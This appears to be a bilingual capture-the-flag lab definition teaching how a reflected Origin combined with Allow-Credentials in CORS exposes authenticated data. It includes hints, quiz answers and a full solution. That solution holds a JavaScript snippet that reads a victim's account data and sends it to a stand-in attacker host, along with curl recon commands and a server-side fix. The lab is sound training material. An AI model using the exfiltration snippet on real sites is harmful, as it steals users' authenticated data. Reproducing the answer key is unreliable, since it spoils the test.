@@ -1,0 +1,269 @@
+id: w12-cors
+path: web
+area: web
+level: facile
+score: 4
+order: 15
+tags: [cors, cross-origin, access-control, secure-config]
+guides: [web-recon, metodo, report]
+cwes: [942, 346]
+title: {it: "W12 · CORS: configurazione permissiva", en: "W12 · CORS: permissive configuration"}
+summary:
+  it: "Una piccola API JSON con sessione riflette qualsiasi header Origin in Access-Control-Allow-Origin e aggiunge Allow-Credentials: true. Un sito malevolo puo' cosi' leggere, dal browser della vittima loggata, la risposta di un endpoint autenticato che restituisce la flag."
+  en: "A small JSON API with a session reflects any Origin header into Access-Control-Allow-Origin and adds Allow-Credentials: true. A malicious site can then read, from the logged-in victim's browser, the response of an authenticated endpoint that returns the flag."
+lesson:
+  it: |
+    ## La Same-Origin Policy
+    Il browser applica la **Same-Origin Policy (SOP)**: lo JavaScript di una pagina puo' fare richieste
+    verso un'altra *origine* (schema + host + porta), ma **non puo' leggerne la risposta** se l'origine
+    e' diversa. E' questo che impedisce al sito `https://evil.example` di leggere la tua posta o il tuo
+    conto su un altro sito dove sei loggato.
+
+    ## Che cos'e' CORS
+    **CORS** (*Cross-Origin Resource Sharing*) e' il meccanismo con cui un server **rilassa** la SOP in
+    modo controllato, dicendo al browser *quali* origini possono leggere le sue risposte. Lo fa con alcuni
+    header di risposta:
+    - `Access-Control-Allow-Origin` (ACAO): l'origine autorizzata a leggere la risposta;
+    - `Access-Control-Allow-Credentials` (ACAC): se vale `true`, il browser invia e consente l'uso dei
+      **cookie / credenziali** nella richiesta cross-origin.
+
+    ## Il difetto: riflettere l'Origin con le credenziali (CWE-942 / CWE-346)
+    La combinazione pericolosa e' questa:
+    ```
+    Access-Control-Allow-Origin: <riflette l'Origin della richiesta>
+    Access-Control-Allow-Credentials: true
+    ```
+    Il server **rispecchia** l'header `Origin` ricevuto invece di confrontarlo con una lista fissa. Di
+    fatto *qualsiasi* sito diventa un'origine autorizzata, **e** con le credenziali. Se la vittima e'
+    loggata (ha il cookie di sessione), una pagina su `https://evil.example` fa una `fetch` verso l'API
+    `con i cookie della vittima`, il browser vede la coppia ACAO-riflesso + ACAC:true e **consegna la
+    risposta autenticata** allo script malevolo.
+    > Nota: `Access-Control-Allow-Origin: *` **non** puo' essere combinato con `Allow-Credentials: true`
+    > (il browser rifiuta). Per questo l'errore classico e' *riflettere* l'Origin: aggira quel limite.
+
+    ## Come si cerca
+    - guarda gli **header di risposta** CORS: `curl -s -i -H 'Origin: https://evil.example' ...`;
+    - verifica se l'ACAO **cambia** al cambiare dell'Origin inviato (segno di riflessione);
+    - controlla se insieme compare `Access-Control-Allow-Credentials: true`;
+    - individua un endpoint **autenticato** che restituisce dati sensibili leggibili cross-origin.
+  en: |
+    ## The Same-Origin Policy
+    The browser enforces the **Same-Origin Policy (SOP)**: a page's JavaScript may send requests to another
+    *origin* (scheme + host + port), but **cannot read the response** if the origin differs. This is what
+    stops `https://evil.example` from reading your mail or your bank account on another site where you are
+    logged in.
+
+    ## What CORS is
+    **CORS** (*Cross-Origin Resource Sharing*) is how a server **relaxes** the SOP in a controlled way, by
+    telling the browser *which* origins may read its responses. It does so with a few response headers:
+    - `Access-Control-Allow-Origin` (ACAO): the origin allowed to read the response;
+    - `Access-Control-Allow-Credentials` (ACAC): if `true`, the browser sends and allows the use of
+      **cookies / credentials** on the cross-origin request.
+
+    ## The flaw: reflecting the Origin with credentials (CWE-942 / CWE-346)
+    The dangerous combination is this:
+    ```
+    Access-Control-Allow-Origin: <reflects the request's Origin>
+    Access-Control-Allow-Credentials: true
+    ```
+    The server **mirrors** the received `Origin` header instead of comparing it against a fixed list. In
+    effect *any* site becomes an allowed origin, **and** with credentials. If the victim is logged in (has
+    the session cookie), a page on `https://evil.example` does a `fetch` to the API `with the victim's
+    cookies`, the browser sees the reflected-ACAO + ACAC:true pair and **hands the authenticated response**
+    to the malicious script.
+    > Note: `Access-Control-Allow-Origin: *` **cannot** be combined with `Allow-Credentials: true` (the
+    > browser refuses). That is why the classic mistake is to *reflect* the Origin: it sidesteps that limit.
+
+    ## How to look
+    - inspect the CORS **response headers**: `curl -s -i -H 'Origin: https://evil.example' ...`;
+    - check whether ACAO **changes** when you change the Origin you send (a sign of reflection);
+    - check whether `Access-Control-Allow-Credentials: true` appears alongside it;
+    - find an **authenticated** endpoint returning sensitive data that is readable cross-origin.
+briefing:
+  it: |
+    Il **Portale Cliente** e' su **http://10.66.18.10/**. Per la demo sei gia' autenticato: visitando la
+    home il portale ti imposta un **cookie di sessione** (`session`), che l'API accetta anche come
+    `Authorization: Bearer <token>`.
+
+    L'API espone:
+    - `GET /api/me` — il tuo profilo (nome, email);
+    - `GET /api/account` — i dettagli riservati del tuo account.
+
+    Obiettivi:
+    1. osserva gli **header CORS** delle risposte dell'API inviando un header `Origin` a piacere;
+    2. mostra che il server **riflette** la tua `Origin` in `Access-Control-Allow-Origin` e aggiunge
+       `Access-Control-Allow-Credentials: true`, e spiega perche' questo permette a un sito terzo di
+       leggere la risposta autenticata;
+    3. leggi l'endpoint sensibile autenticato e recupera la **flag** (flag `cors`);
+    4. indica la **classe di vulnerabilita'**, la **coppia di header** pericolosa e il **rimedio**.
+
+    Le flag hanno la forma `ACADEMY{...}`.
+  en: |
+    The **Customer Portal** is at **http://10.66.18.10/**. For the demo you are already authenticated:
+    visiting the home sets a **session cookie** (`session`), which the API also accepts as
+    `Authorization: Bearer <token>`.
+
+    The API exposes:
+    - `GET /api/me` — your profile (name, email);
+    - `GET /api/account` — your account's confidential details.
+
+    Goals:
+    1. inspect the **CORS headers** of the API responses by sending an arbitrary `Origin` header;
+    2. show that the server **reflects** your `Origin` into `Access-Control-Allow-Origin` and adds
+       `Access-Control-Allow-Credentials: true`, and explain why this lets a third-party site read the
+       authenticated response;
+    3. read the authenticated sensitive endpoint and recover the **flag** (flag `cors`);
+    4. state the **vulnerability class**, the dangerous **header pair** and the **fix**.
+
+    Flags look like `ACADEMY{...}`.
+networks:
+  - {name: lan, subnet: 10.66.18.0/24, attacker: true}
+hosts:
+  - {name: web, build: app, hostname: portale, ips: {lan: 10.66.18.10}, mem_mb: 96, cpus: 0.5}
+flags:
+  - {id: cors, title: {it: "Dati dell'account letti cross-origin (CORS permissivo)", en: "Account data read cross-origin (permissive CORS)"}, points: 40, host: web, path: /app/data/flag.txt, owner: "web:web", mode: "0640"}
+questions:
+  - {id: classe, points: 5, prompt: {it: "Di quale classe di vulnerabilita' si tratta? (sigla o header di controllo)", en: "Which vulnerability class is this? (acronym or the controlling header)"}, answers: ["cors", "cross-origin resource sharing", "access-control-allow-origin", "re:cors|cross.?origin|access.?control.?allow.?origin"]}
+  - {id: header, points: 5, prompt: {it: "Qual e' la combinazione di header pericolosa che abilita l'attacco?", en: "Which header combination enables the attack?"}, answers: ["riflette l'origin con allow-credentials true", "reflected origin + allow-credentials", "re:reflect|wildcard|allow.?credentials|origin"]}
+  - {id: fix, points: 5, prompt: {it: "Qual e' il rimedio corretto lato server?", en: "What is the correct server-side fix?"}, answers: ["allow-list di origini fidate, mai riflettere l'origin", "strict allow-list, no reflected origin with credentials", "re:allow.?list|whitelist|strict.?origin|no.?reflect|not.?credential"]}
+hints:
+  - {cost: 2, text: {it: "Non basta leggere il corpo: guarda gli **header di risposta** CORS. Da terminale: `curl -s -i -H 'Origin: https://evil.example' http://10.66.18.10/api/me`. Cerca righe che iniziano con `Access-Control-...`.", en: "Don't just read the body: look at the CORS **response headers**. From the terminal: `curl -s -i -H 'Origin: https://evil.example' http://10.66.18.10/api/me`. Look for lines starting with `Access-Control-...`."}}
+  - {cost: 3, text: {it: "Cambia il valore dell'`Origin` che invii e riguarda l'`Access-Control-Allow-Origin` nella risposta: e' sempre **uguale** a quello che hai mandato. Il server **riflette** qualsiasi origine, e in piu' risponde `Access-Control-Allow-Credentials: true`.", en: "Change the `Origin` value you send and look again at `Access-Control-Allow-Origin` in the response: it always **equals** what you sent. The server **reflects** any origin, and on top of that answers `Access-Control-Allow-Credentials: true`."}}
+  - {cost: 5, text: {it: "Con quella coppia di header una pagina su un'origine qualsiasi puo' leggere, con i cookie della vittima, un endpoint **autenticato**. Qui l'endpoint sensibile e' `GET /api/account`: con il cookie `session` (o `Authorization: Bearer <token>`) restituisce `account_flag` = la flag.", en: "With that header pair a page on any origin can read, with the victim's cookies, an **authenticated** endpoint. Here the sensitive endpoint is `GET /api/account`: with the `session` cookie (or `Authorization: Bearer <token>`) it returns `account_flag` = the flag."}}
+solution:
+  it: |
+    ## 1. Ricognizione degli header CORS
+    L'API accetta la sessione via cookie `session` o header `Authorization: Bearer <token>`. Invia una
+    richiesta con un `Origin` a piacere e guarda gli **header di risposta** (`-i`):
+    ```
+    curl -s -i -H 'Origin: https://evil.example' http://10.66.18.10/api/me
+    ```
+    Nella risposta compaiono:
+    ```
+    Access-Control-Allow-Origin: https://evil.example
+    Access-Control-Allow-Credentials: true
+    ```
+    L'`Access-Control-Allow-Origin` e' **identico** all'`Origin` inviato: il server lo **riflette**.
+    Riprova cambiando l'origine (`-H 'Origin: https://altro.test'`) e l'ACAO la segue: e' una riflessione
+    di *qualsiasi* origine (CWE-942 / CWE-346), per di piu' con `Allow-Credentials: true`.
+
+    ## 2. Perche' e' sfruttabile
+    La vittima e' loggata (ha il cookie `session`). Una pagina ospitata su `https://evil.example` esegue:
+    ```
+    // sul sito dell'attaccante, nel browser della vittima loggata
+    fetch("http://10.66.18.10/api/account", { credentials: "include" })
+      .then(r => r.text()).then(flag => /* esfiltra */ fetch("https://evil.example/log?d=" + btoa(flag)));
+    ```
+    Il browser allega i cookie della vittima, il server riflette `Origin: https://evil.example` e aggiunge
+    `Allow-Credentials: true`, quindi il browser **lascia leggere** la risposta allo script malevolo.
+
+    ## 3. Lettura dell'endpoint sensibile (flag `cors`)
+    L'endpoint autenticato `GET /api/account` restituisce la flag, letta dal disco al momento della
+    richiesta. Dal terminale, simulando la sessione della vittima con il cookie (oppure il bearer):
+    ```
+    # con il cookie di sessione
+    curl -s -H 'Origin: https://evil.example' \
+         -b 'session=demo-7f3a9c2b5e1d4068' \
+         http://10.66.18.10/api/account
+    # equivalente con il token
+    curl -s -H 'Origin: https://evil.example' \
+         -H 'Authorization: Bearer demo-7f3a9c2b5e1d4068' \
+         http://10.66.18.10/api/account
+    ```
+    Il campo `account_flag` contiene `ACADEMY{...}`: e' la flag `cors`. (La home `/` e' pubblica e **non**
+    contiene la flag; serve solo a impostare il cookie di sessione nel browser.)
+
+    ## 4. Rimedio (il cuore del laboratorio)
+    Il problema non e' "usare CORS", ma **come** lo si configura. Correzioni, lato server:
+    - **allow-list rigida** di origini fidate, decisa **lato server**; confronta l'`Origin` ricevuto con
+      quella lista e rispondi ACAO **solo** se e' presente;
+    - **non riflettere mai** un `Origin` arbitrario rimandandolo nell'header;
+    - **non combinare mai** `Access-Control-Allow-Origin: *` *ne'* un origin riflesso con
+      `Access-Control-Allow-Credentials: true`;
+    - se non servono credenziali cross-origin, **non** impostare `Allow-Credentials` affatto;
+    - **restringi lo scope per rotta**: esponi cross-origin solo gli endpoint che devono esserlo, mai quelli
+      autenticati/sensibili;
+    - aggiungi `Vary: Origin` quando la risposta dipende dall'origine, per non avvelenare le cache.
+    ```
+    ALLOWED = {"https://app.fidato.example"}          # allow-list fissa
+    origin = request.headers.get("Origin")
+    if origin in ALLOWED:                              # mai riflettere l'ignoto
+        resp["Access-Control-Allow-Origin"] = origin   # solo origini note
+        resp["Access-Control-Allow-Credentials"] = "true"
+        resp["Vary"] = "Origin"
+    # altrimenti: nessun header CORS -> il browser blocca la lettura cross-origin
+    ```
+
+    ## 5. Nel report
+    - **CORS permissivo / riflessione dell'Origin con credenziali** (CWE-942, CWE-346): il server riflette
+      qualunque `Origin` in `Access-Control-Allow-Origin` e aggiunge `Allow-Credentials: true`, cosi' un
+      sito terzo legge le risposte autenticate della vittima. Rimedio: allow-list rigida lato server, mai
+      riflettere l'Origin, mai `*`/origin-riflesso con credenziali, scope per rotta.
+  en: |
+    ## 1. Recon the CORS headers
+    The API accepts the session via the `session` cookie or the `Authorization: Bearer <token>` header.
+    Send a request with an arbitrary `Origin` and look at the **response headers** (`-i`):
+    ```
+    curl -s -i -H 'Origin: https://evil.example' http://10.66.18.10/api/me
+    ```
+    The response shows:
+    ```
+    Access-Control-Allow-Origin: https://evil.example
+    Access-Control-Allow-Credentials: true
+    ```
+    `Access-Control-Allow-Origin` is **identical** to the `Origin` you sent: the server **reflects** it. Try
+    again with a different origin (`-H 'Origin: https://other.test'`) and ACAO follows it: it reflects *any*
+    origin (CWE-942 / CWE-346), and on top of that with `Allow-Credentials: true`.
+
+    ## 2. Why it is exploitable
+    The victim is logged in (has the `session` cookie). A page hosted on `https://evil.example` runs:
+    ```
+    // on the attacker's site, in the logged-in victim's browser
+    fetch("http://10.66.18.10/api/account", { credentials: "include" })
+      .then(r => r.text()).then(flag => /* exfiltrate */ fetch("https://evil.example/log?d=" + btoa(flag)));
+    ```
+    The browser attaches the victim's cookies, the server reflects `Origin: https://evil.example` and adds
+    `Allow-Credentials: true`, so the browser **lets the malicious script read** the response.
+
+    ## 3. Read the sensitive endpoint (flag `cors`)
+    The authenticated endpoint `GET /api/account` returns the flag, read from disk at request time. From the
+    terminal, simulating the victim's session with the cookie (or the bearer):
+    ```
+    # with the session cookie
+    curl -s -H 'Origin: https://evil.example' \
+         -b 'session=demo-7f3a9c2b5e1d4068' \
+         http://10.66.18.10/api/account
+    # equivalent with the token
+    curl -s -H 'Origin: https://evil.example' \
+         -H 'Authorization: Bearer demo-7f3a9c2b5e1d4068' \
+         http://10.66.18.10/api/account
+    ```
+    The `account_flag` field contains `ACADEMY{...}`: the `cors` flag. (The home `/` is public and does
+    **not** contain the flag; it only sets the session cookie in the browser.)
+
+    ## 4. Remediation (the heart of the lab)
+    The problem is not "using CORS" but **how** it is configured. Fixes, server-side:
+    - a **strict allow-list** of trusted origins, decided **server-side**; compare the received `Origin`
+      against that list and answer ACAO **only** if it is present;
+    - **never reflect** an arbitrary `Origin` back into the header;
+    - **never combine** `Access-Control-Allow-Origin: *` *nor* a reflected origin with
+      `Access-Control-Allow-Credentials: true`;
+    - if cross-origin credentials are not needed, do **not** set `Allow-Credentials` at all;
+    - **scope per route**: expose cross-origin only the endpoints that must be, never the
+      authenticated/sensitive ones;
+    - add `Vary: Origin` when the response depends on the origin, to avoid poisoning caches.
+    ```
+    ALLOWED = {"https://app.trusted.example"}         # fixed allow-list
+    origin = request.headers.get("Origin")
+    if origin in ALLOWED:                             # never reflect the unknown
+        resp["Access-Control-Allow-Origin"] = origin  # only known origins
+        resp["Access-Control-Allow-Credentials"] = "true"
+        resp["Vary"] = "Origin"
+    # otherwise: no CORS headers -> the browser blocks the cross-origin read
+    ```
+
+    ## 5. In the report
+    - **Permissive CORS / reflected Origin with credentials** (CWE-942, CWE-346): the server reflects any
+      `Origin` into `Access-Control-Allow-Origin` and adds `Allow-Credentials: true`, so a third-party site
+      reads the victim's authenticated responses. Fix: a strict server-side allow-list, never reflect the
+      Origin, never `*`/reflected-origin with credentials, scope per route.
